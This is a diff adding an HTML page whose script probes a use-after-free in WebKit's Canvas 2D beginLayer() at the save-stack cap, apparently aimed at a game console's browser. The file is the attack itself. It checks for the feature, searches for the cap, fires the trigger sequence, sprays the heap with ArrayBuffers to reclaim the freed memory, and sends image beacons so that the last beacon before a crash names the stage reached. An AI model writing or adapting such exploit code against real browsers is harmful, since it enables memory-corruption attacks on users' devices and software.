@@ -1,0 +1,131 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p885 — Canvas 2D beginLayer() UAF at MaxSaveCount (upstream commit
+// e0558372aa, WebKit Weekly 2026-W38; fixed after 2.54.3, Nov-2026).
+//
+// LAW: beginLayer() treated realizeSaves() as infallible. At the
+// save-stack cap, realizeSavesLoop() refuses to push, leaving
+// m_unrealizedSaveCount nonzero; the next beginLayer() still constructs
+// a CanvasLayerContextSwitcher whose ctor caches effectiveDrawingContext()
+// RAW, then stores the RefPtr into the SAME top State.slot — releasing
+// the previous sole-owned switcher, whose dtor frees the GraphicsContext
+// the new switcher cached raw. Subsequent draws deref the dangling ctx.
+//
+// The recipe (layout test shape):
+//   L1: beginLayer() until cap (or: fill with saves so stack is at cap)
+//   L2: beginLayer() once more   <-- frees the PREVIOUS layer's ctx
+//   L3: draw via the ctx (fillRect) -> stale deref
+//   L4: beginLayer() again -> dtor runs over freed GraphicsContext
+//
+// Sections:
+//   S1: census — beginLayer/endLayer presence on CanvasRenderingContext2D
+//   S2: cap discovery ladder — save()×N then realize via draw, find the
+//       MaxSaveCount warning behavior / no-crash baseline
+//   S3: the recipe — ladder of cap candidates, deterministic beacon before
+//       each risky step so the dying console's LAST beacon names the stage
+//   S4: if survive at all caps -> reclaim attempt after the suspected free
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){ try{ new Image().src='/beacon/p885-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){} say('['+tag+'] '+d); }
+
+function main(){
+  bk('BOOT','beginLayer UAF @ MaxSaveCount (W38)');
+
+  // ---- S1: census ----
+  var c = document.createElement('canvas');
+  c.width = 16; c.height = 16;
+  var ctx = c.getContext('2d');
+  var hasBL = typeof ctx.beginLayer;
+  var hasEL = typeof ctx.endLayer;
+  bk('S1', 'beginLayer=' + hasBL + ' endLayer=' + hasEL);
+  if (hasBL === 'undefined'){
+    bk('CLOSED', 'canvas-layers feature absent on 14.23 — W38 unreachable');
+    return;
+  }
+
+  // ---- S2: cap discovery ----
+  // realizeSavesLoop() caps the materialized stack at MaxSaveCount.
+  // Push an absurd number of saves and then draw to realize; if the
+  // engine refuses silently we still have m_unrealizedSaveCount nonzero,
+  // which is exactly the bug precondition.
+  var caps = [64, 128, 256, 512, 1024, 2048, 4096];
+  for (var ci = 0; ci < caps.length; ci++){
+    var cap = caps[ci];
+    var tc = document.createElement('canvas');
+    tc.width = 16; tc.height = 16;
+    var tctx = tc.getContext('2d');
+    try{
+      for (var s = 0; s < cap; s++) tctx.save();
+      tctx.fillRect(0, 0, 1, 1);            // realize pass
+      for (var r = 0; r < cap; r++) tctx.restore();
+      bk('S2', 'cap=' + cap + ' baseline SURVIVED');
+    }catch(e){
+      bk('S2-ERR', 'cap=' + cap + ' threw: ' + String(e).slice(0, 60));
+    }
+  }
+
+  // ---- S3: the recipe ----
+  // For each candidate cap: fresh canvas, push cap saves (leave them
+  // UNREALIZED — no drawing op between saves and beginLayer), then
+  // beginLayer() x3 with beacon before each, then a draw.
+  // Ladder ordered smallest-first; the LAST beacon before a loss of
+  // connectivity names the stage.
+  for (var li = 0; li < caps.length; li++){
+    var cap2 = caps[li];
+    (function(cap){
+      var qc = document.createElement('canvas');
+      qc.width = 16; qc.height = 16;
+      var qctx = qc.getContext('2d');
+      for (var s2 = 0; s2 < cap; s2++) qctx.save();
+      bk('L1', 'cap=' + cap + ' saves pushed, beginLayer #1');
+      qctx.beginLayer && qctx.beginLayer({});
+      bk('L1b', 'cap=' + cap + ' beginLayer #2');
+      qctx.beginLayer && qctx.beginLayer({});
+      bk('L2', 'cap=' + cap + ' draw (stale deref gate)');
+      try{ qctx.fillRect(0, 0, 4, 4); }catch(e){}
+      bk('L2b', 'cap=' + cap + ' draw survived');
+      bk('L3', 'cap=' + cap + ' beginLayer #3 (dtor over freed)');
+      try{ qctx.beginLayer && qctx.beginLayer({}); }catch(e){}
+      bk('L3b', 'cap=' + cap + ' beginLayer #3 survived');
+      try{ qctx.endLayer && qctx.endLayer(); }catch(e){}
+      bk('L4', 'cap=' + cap + ' endLayer survived — RECIPE DID NOT FIRE');
+    })(cap2);
+  }
+
+  // ---- S4: reclaim pass ----
+  // If the recipe survived everywhere, the cap path may not be reachable
+  // (realizeSaves may auto-run inside beginLayer on the PS5 build).
+  // Last resort: interleave draw + save to force realization, then
+  // beginLayer past whatever cap exists, spray between the two calls.
+  try{
+    var zc = document.createElement('canvas');
+    zc.width = 16; zc.height = 16;
+    var zctx = zc.getContext('2d');
+    for (var z = 0; z < 1024; z++){
+      zctx.save();
+      if ((z & 63) === 63) zctx.fillRect(0, 0, 1, 1);  // realize chunks
+    }
+    zctx.beginLayer && zctx.beginLayer({});
+    // spray in the free window
+    var sprays = [];
+    for (var f = 0; f < 256; f++){
+      var ab = new ArrayBuffer(768);
+      new Uint32Array(ab)[0] = 0x41424340 + f;
+      sprays.push(ab);
+    }
+    bk('S4', '1024 saves realized + beginLayer + 256x768B spray done');
+    zctx.beginLayer && zctx.beginLayer({});
+    bk('S4b', 'second beginLayer survived');
+    try{ zctx.fillRect(0, 0, 4, 4); }catch(e){}
+    bk('S4c', 'post-spray draw survived');
+    bk('DONE', 'all caps survived — W38 likely patched or unreachable');
+  }catch(e){
+    bk('S4-ERR', String(e).slice(0, 60));
+  }
+}
+main();
+</script>
+</body>
+</html>
